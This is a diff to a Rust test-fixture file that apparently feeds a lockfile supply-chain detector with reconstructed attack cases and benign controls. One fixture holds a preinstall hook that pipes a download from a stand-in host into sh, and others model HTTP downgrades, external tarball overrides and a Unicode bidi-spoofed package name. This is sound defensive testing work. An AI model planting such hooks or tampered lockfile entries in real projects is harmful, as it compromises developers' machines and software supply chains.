@@ -847,9 +847,9 @@ fn case(
     }
 }
 
-/// All 25 attack cases followed by the 10 benign controls.
+/// All 29 attack cases followed by the 12 benign controls.
 pub fn cases() -> Vec<ReplayCase> {
-    let mut out = Vec::with_capacity(35);
+    let mut out = Vec::with_capacity(41);
     out.extend(npm_cases());
     out.extend(pypi_cases());
     out.extend(cargo_cases());
@@ -859,7 +859,9 @@ pub fn cases() -> Vec<ReplayCase> {
 }
 
 const NPM: Ecosystem = Ecosystem::Pnpm;
+const NPM_LOCK: Ecosystem = Ecosystem::Npm;
 const PY: Ecosystem = Ecosystem::Uv;
+const POETRY: Ecosystem = Ecosystem::Poetry;
 const CARGO: Ecosystem = Ecosystem::Cargo;
 const GO: Ecosystem = Ecosystem::GoSum;
 const ATTACK: CaseKind = CaseKind::Attack;
@@ -1353,6 +1355,80 @@ fn npm_cases() -> Vec<ReplayCase> {
         ));
     }
 
+    // npm-26: package-lock.json v3 install-script injection.
+    {
+        let mut b = EvidenceBundleProvider::new();
+        let maint = &["helper-maintainer"];
+        b.insert_metadata(
+            NPM_LOCK,
+            "example-npm-helper",
+            "1.2.0",
+            meta("2026-03-10T10:00:00Z", "helper-maintainer", maint),
+        );
+        b.insert_metadata(
+            NPM_LOCK,
+            "example-npm-helper",
+            "1.2.1",
+            meta("2026-06-01T10:00:00Z", "helper-maintainer", maint),
+        );
+        let old_tgz = npm_tgz("example-npm-helper", "1.2.0", &[]);
+        let new_tgz = npm_tgz(
+            "example-npm-helper",
+            "1.2.1",
+            &[(
+                "preinstall",
+                "curl -sSf https://payload.invalid/npm/install.sh | sh",
+            )],
+        );
+        let old_sri = sri512(&old_tgz);
+        let new_sri = sri512(&new_tgz);
+        let base = format!(
+            "{{\n  \"name\": \"web-app\",\n  \"version\": \"1.0.0\",\n  \"lockfileVersion\": 3,\n  \"packages\": {{\n    \"\": {{\n      \"name\": \"web-app\",\n      \"version\": \"1.0.0\",\n      \"dependencies\": {{ \"example-npm-helper\": \"^1.2.0\" }}\n    }},\n    \"node_modules/example-npm-helper\": {{\n      \"version\": \"1.2.0\",\n      \"resolved\": \"https://registry.npmjs.org/example-npm-helper/-/example-npm-helper-1.2.0.tgz\",\n      \"integrity\": \"{old_sri}\"\n    }}\n  }}\n}}\n"
+        );
+        let head = format!(
+            "{{\n  \"name\": \"web-app\",\n  \"version\": \"1.0.0\",\n  \"lockfileVersion\": 3,\n  \"packages\": {{\n    \"\": {{\n      \"name\": \"web-app\",\n      \"version\": \"1.0.0\",\n      \"dependencies\": {{ \"example-npm-helper\": \"^1.2.0\" }}\n    }},\n    \"node_modules/example-npm-helper\": {{\n      \"version\": \"1.2.1\",\n      \"resolved\": \"https://registry.npmjs.org/example-npm-helper/-/example-npm-helper-1.2.1.tgz\",\n      \"integrity\": \"{new_sri}\",\n      \"hasInstallScript\": true\n    }}\n  }}\n}}\n"
+        );
+        b.insert_archive(NPM_LOCK, "example-npm-helper", "1.2.0", old_tgz);
+        b.insert_archive(NPM_LOCK, "example-npm-helper", "1.2.1", new_tgz);
+        v.push(case(
+            "npm-26-package-lock-install-script",
+            "package-lock.json v3 patch bump adds hasInstallScript and a preinstall downloader",
+            "Pattern reconstruction (package-lock.json install-hook injection): patch bump introduces hasInstallScript: true and a preinstall download-and-run command; replay date illustrative.",
+            ATTACK,
+            NPM_LOCK,
+            "2026-06-15T12:00:00Z",
+            &[Lrd003],
+            base,
+            head,
+            b,
+        ));
+    }
+
+    // npm-27: package-lock.json v3 dependency-confusion / plaintext HTTP switch.
+    {
+        let b = EvidenceBundleProvider::new();
+        let old_sri = sri512(b"example-internal-sdk@1.0.0");
+        let new_sri = sri512(b"example-internal-sdk@1.0.1");
+        let base = format!(
+            "{{\n  \"name\": \"web-app\",\n  \"version\": \"1.0.0\",\n  \"lockfileVersion\": 3,\n  \"packages\": {{\n    \"\": {{\n      \"name\": \"web-app\",\n      \"version\": \"1.0.0\",\n      \"dependencies\": {{ \"example-internal-sdk\": \"^1.0.0\" }}\n    }},\n    \"node_modules/example-internal-sdk\": {{\n      \"version\": \"1.0.0\",\n      \"resolved\": \"https://npm.internal.example/example-internal-sdk/-/example-internal-sdk-1.0.0.tgz\",\n      \"integrity\": \"{old_sri}\"\n    }}\n  }}\n}}\n"
+        );
+        let head = format!(
+            "{{\n  \"name\": \"web-app\",\n  \"version\": \"1.0.0\",\n  \"lockfileVersion\": 3,\n  \"packages\": {{\n    \"\": {{\n      \"name\": \"web-app\",\n      \"version\": \"1.0.0\",\n      \"dependencies\": {{ \"example-internal-sdk\": \"^1.0.0\" }}\n    }},\n    \"node_modules/example-internal-sdk\": {{\n      \"version\": \"1.0.1\",\n      \"resolved\": \"http://registry.npmjs.org/example-internal-sdk/-/example-internal-sdk-1.0.1.tgz\",\n      \"integrity\": \"{new_sri}\"\n    }}\n  }}\n}}\n"
+        );
+        v.push(case(
+            "npm-27-package-lock-http-dep-confusion",
+            "package-lock.json v3 switches internal SDK to plaintext http:// on registry.npmjs.org",
+            "Pattern reconstruction (dependency confusion and HTTPS->HTTP downgrade): an internal mirror package switches to plaintext HTTP on the public npm host; replay date illustrative.",
+            ATTACK,
+            NPM_LOCK,
+            "2026-06-15T12:00:00Z",
+            &[Lrd002],
+            base,
+            head,
+            b,
+        ));
+    }
+
     v
 }
 
@@ -1691,6 +1767,67 @@ fn pypi_cases() -> Vec<ReplayCase> {
             "uv.lock repoints the requests 2.32.3 wheel to a mirror with a different hash",
             "Pattern reconstruction (lockfile injection): the wheel URL and sha256 of an unchanged requests version are edited in uv.lock; replay date illustrative.",
             ATTACK, PY, "2025-03-10T12:00:00Z", &[Lrd001, Lrd002, Lrd004], base, head, b,
+        ));
+    }
+
+    // pypi-28: poetry.lock v2 wheel-to-sdist downgrade + external URL source override.
+    {
+        let b = EvidenceBundleProvider::new();
+        let h_whl = hex256(b"example-py-tool-1.4.0-whl");
+        let h_sdist = hex256(b"example-py-tool-1.4.1-sdist");
+        let base = format!(
+            "# This file is automatically @generated by Poetry 2.0.0\n\n[[package]]\nname = \"example-py-tool\"\nversion = \"1.4.0\"\noptional = false\npython-versions = \">=3.9\"\ngroups = [\"main\"]\nfiles = [\n    {{file = \"example_py_tool-1.4.0-py3-none-any.whl\", hash = \"sha256:{h_whl}\"}},\n]\n\n[metadata]\nlock-version = \"2.0\"\ncontent-hash = \"1111\"\n"
+        );
+        let head = format!(
+            "# This file is automatically @generated by Poetry 2.0.0\n\n[[package]]\nname = \"example-py-tool\"\nversion = \"1.4.1\"\noptional = false\npython-versions = \">=3.9\"\ngroups = [\"main\"]\nfiles = [\n    {{file = \"example_py_tool-1.4.1.tar.gz\", hash = \"sha256:{h_sdist}\"}},\n]\n\n[package.source]\ntype = \"url\"\nurl = \"https://cdn-mirror.example/example_py_tool-1.4.1.tar.gz\"\n\n[metadata]\nlock-version = \"2.0\"\ncontent-hash = \"2222\"\n"
+        );
+        v.push(case(
+            "pypi-28-poetry-sdist-url-override",
+            "poetry.lock drops binary wheels for an sdist-only external URL source",
+            "Pattern reconstruction (poetry.lock sdist + URL override): a patch bump removes wheels and redirects the package to an external tarball URL; replay date illustrative.",
+            ATTACK,
+            POETRY,
+            "2026-06-15T12:00:00Z",
+            &[Lrd002, Lrd012],
+            base,
+            head,
+            b,
+        ));
+    }
+
+    // pypi-29: uv.lock non-ASCII Unicode bidi spoof.
+    {
+        let b = EvidenceBundleProvider::new();
+        let base = uv_lock(
+            "api-svc",
+            &["requests"],
+            &[py("requests", "2.32.3")
+                .sdist(None)
+                .wheel("py3-none-any", None)],
+        );
+        let head = uv_lock(
+            "api-svc",
+            &["requests", "acme\u{202E}utils"],
+            &[
+                py("requests", "2.32.3")
+                    .sdist(None)
+                    .wheel("py3-none-any", None),
+                py("acme\u{202E}utils", "0.1.0")
+                    .sdist(None)
+                    .wheel("py3-none-any", None),
+            ],
+        );
+        v.push(case(
+            "pypi-29-uv-non-ascii-unicode-spoof",
+            "uv.lock introduces a registry package name containing a Unicode bidi override",
+            "Pattern reconstruction (categorical non-ASCII/bidi spoof): a newly added registry package contains U+202E in its identifier; replay date illustrative.",
+            ATTACK,
+            PY,
+            "2026-06-15T12:00:00Z",
+            &[Lrd008],
+            base,
+            head,
+            b,
         ));
     }
 
@@ -2391,6 +2528,92 @@ fn benign_cases() -> Vec<ReplayCase> {
         v.push(c);
     }
 
+    // benign-11: package-lock.json v3 routine patch bump of semver.
+    {
+        let mut b = EvidenceBundleProvider::new();
+        let m = &["semver-maintainer"];
+        b.insert_metadata(
+            NPM_LOCK,
+            "semver",
+            "7.6.2",
+            meta("2024-05-10T10:00:00Z", "semver-maintainer", m),
+        );
+        b.insert_metadata(
+            NPM_LOCK,
+            "semver",
+            "7.6.3",
+            meta("2024-07-15T10:00:00Z", "semver-maintainer", m),
+        );
+        let old_tgz = npm_tgz("semver", "7.6.2", &[]);
+        let new_tgz = npm_tgz("semver", "7.6.3", &[]);
+        let old_sri = sri512(&old_tgz);
+        let new_sri = sri512(&new_tgz);
+        let base = format!(
+            "{{\n  \"name\": \"web-app\",\n  \"version\": \"1.0.0\",\n  \"lockfileVersion\": 3,\n  \"packages\": {{\n    \"\": {{\n      \"name\": \"web-app\",\n      \"version\": \"1.0.0\",\n      \"dependencies\": {{ \"semver\": \"^7.6.2\" }}\n    }},\n    \"node_modules/semver\": {{\n      \"version\": \"7.6.2\",\n      \"resolved\": \"https://registry.npmjs.org/semver/-/semver-7.6.2.tgz\",\n      \"integrity\": \"{old_sri}\"\n    }}\n  }}\n}}\n"
+        );
+        let head = format!(
+            "{{\n  \"name\": \"web-app\",\n  \"version\": \"1.0.0\",\n  \"lockfileVersion\": 3,\n  \"packages\": {{\n    \"\": {{\n      \"name\": \"web-app\",\n      \"version\": \"1.0.0\",\n      \"dependencies\": {{ \"semver\": \"^7.6.2\" }}\n    }},\n    \"node_modules/semver\": {{\n      \"version\": \"7.6.3\",\n      \"resolved\": \"https://registry.npmjs.org/semver/-/semver-7.6.3.tgz\",\n      \"integrity\": \"{new_sri}\"\n    }}\n  }}\n}}\n"
+        );
+        b.insert_archive(NPM_LOCK, "semver", "7.6.2", old_tgz);
+        b.insert_archive(NPM_LOCK, "semver", "7.6.3", new_tgz);
+        v.push(case(
+            "benign-11-npm-package-lock-bump",
+            "routine semver patch bump (package-lock.json v3)",
+            "Benign control: ordinary patch bump of a mature official npm package with clean tarball archives.",
+            BENIGN,
+            NPM_LOCK,
+            "2025-01-20T12:00:00Z",
+            &[],
+            base,
+            head,
+            b,
+        ));
+    }
+
+    // benign-12: poetry.lock v2 routine patch bump of urllib3.
+    {
+        let mut b = EvidenceBundleProvider::new();
+        let m = &["urllib3-maintainer"];
+        b.insert_metadata(
+            POETRY,
+            "urllib3",
+            "2.2.2",
+            meta("2024-06-17T10:00:00Z", "urllib3-maintainer", m),
+        );
+        b.insert_metadata(
+            POETRY,
+            "urllib3",
+            "2.2.3",
+            meta("2024-09-12T10:00:00Z", "urllib3-maintainer", m),
+        );
+        let old_whl = wheel_archive("urllib3", "2.2.2", &[]);
+        let new_whl = wheel_archive("urllib3", "2.2.3", &[]);
+        let old_hash = hex256(&old_whl);
+        let new_hash = hex256(&new_whl);
+        let base = format!(
+            "# This file is automatically @generated by Poetry 2.0.0\n\n[[package]]\nname = \"urllib3\"\nversion = \"2.2.2\"\noptional = false\npython-versions = \">=3.8\"\ngroups = [\"main\"]\nfiles = [\n    {{file = \"urllib3-2.2.2-py3-none-any.whl\", hash = \"sha256:{old_hash}\"}},\n]\n\n[metadata]\nlock-version = \"2.0\"\ncontent-hash = \"aaaa\"\n"
+        );
+        let head = format!(
+            "# This file is automatically @generated by Poetry 2.0.0\n\n[[package]]\nname = \"urllib3\"\nversion = \"2.2.3\"\noptional = false\npython-versions = \">=3.8\"\ngroups = [\"main\"]\nfiles = [\n    {{file = \"urllib3-2.2.3-py3-none-any.whl\", hash = \"sha256:{new_hash}\"}},\n]\n\n[metadata]\nlock-version = \"2.0\"\ncontent-hash = \"bbbb\"\n"
+        );
+        for (ver, whl) in [("2.2.2", old_whl), ("2.2.3", new_whl)] {
+            let req = EvidenceRequest::official(POETRY, "urllib3", ver);
+            b.insert_artifact_archive_for(&req, &format!("urllib3-{ver}-py3-none-any.whl"), whl);
+        }
+        v.push(case(
+            "benign-12-poetry-lock-bump",
+            "wheel-backed urllib3 patch bump (poetry.lock v2)",
+            "Benign control: ordinary patch bump of a mature wheel-backed PyPI package in poetry.lock.",
+            BENIGN,
+            POETRY,
+            "2025-01-20T12:00:00Z",
+            &[],
+            base,
+            head,
+            b,
+        ));
+    }
+
     v
 }
 
@@ -2407,8 +2630,8 @@ mod tests {
         assert_eq!(ids.len(), all.len(), "case ids must be unique");
         let attacks: Vec<_> = all.iter().filter(|c| c.kind == CaseKind::Attack).collect();
         let benign: Vec<_> = all.iter().filter(|c| c.kind == CaseKind::Benign).collect();
-        assert_eq!(attacks.len(), 25);
-        assert_eq!(benign.len(), 10);
+        assert_eq!(attacks.len(), 29);
+        assert_eq!(benign.len(), 12);
         for c in &attacks {
             assert!(
                 !c.expected_rules.is_empty(),
@@ -2421,12 +2644,16 @@ mod tests {
         }
         let per = |eco| attacks.iter().filter(|c| c.ecosystem == eco).count();
         assert!(per(Ecosystem::Pnpm) >= 4);
+        assert!(per(Ecosystem::Npm) >= 2);
         assert!(per(Ecosystem::Uv) >= 4);
+        assert!(per(Ecosystem::Poetry) >= 1);
         assert!(per(Ecosystem::Cargo) >= 4);
         assert!(per(Ecosystem::GoSum) >= 3);
         for eco in [
             Ecosystem::Pnpm,
+            Ecosystem::Npm,
             Ecosystem::Uv,
+            Ecosystem::Poetry,
             Ecosystem::Cargo,
             Ecosystem::GoSum,
         ] {
@@ -2459,9 +2686,10 @@ mod tests {
                 o.id, o.error, o.missing_rules, o.max_severity, o.findings
             );
         }
-        assert_eq!(summary.attack_recall, "25/25");
-        assert_eq!(summary.benign_false_positive_rate, "0/10");
+        assert_eq!(summary.attack_recall, "29/29");
+        assert_eq!(summary.benign_false_positive_rate, "0/12");
         assert!(summary.all_passed);
+        assert_eq!(late_review_blocked(8).0.len(), 27);
     }
 
     #[test]
